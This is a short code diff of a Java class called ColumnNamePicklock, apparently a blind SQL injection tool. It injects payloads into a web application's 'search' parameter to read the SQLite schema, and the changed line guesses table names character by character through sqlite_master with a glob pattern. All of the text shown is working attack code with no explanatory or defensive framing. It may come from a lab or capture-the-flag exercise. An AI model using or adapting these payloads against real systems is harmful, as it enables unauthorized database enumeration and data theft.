@@ -14,7 +14,7 @@ public class ColumnNamePicklock {
 
         do {
             Map<String, String> params = new HashMap<>();
-            String value = String.format("' AND 0 < (select count(*) from sqlite_master where name = 'news' AND sql glob 'CREATE* headline TEXT*NUMBER*');--", character);
+            String value = String.format("' AND 0 < (select count(*) from sqlite_master where name glob '%s*');--", character);
             params.put("search", value);
 
             System.out.println("trying " + character);
